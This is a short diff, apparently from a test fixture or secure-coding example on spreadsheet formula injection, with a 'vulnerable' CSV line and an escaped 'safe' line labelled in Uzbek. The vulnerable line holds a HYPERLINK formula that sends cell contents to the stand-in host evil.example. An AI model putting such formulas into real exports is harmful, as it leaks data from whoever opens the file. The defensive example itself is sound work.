@@ -1,0 +1,2 @@
+Zaif versiya:    "=HYPERLINK(""http://evil.example/?d=""&B2;""Batafsil"")";+998 90 111 22 33;-350000;@SUM(1+1)
+Xavfsiz versiya: "'=HYPERLINK(""http://evil.example/?d=""&B2;""Batafsil"")";'+998 90 111 22 33;-350000;'@SUM(1+1)
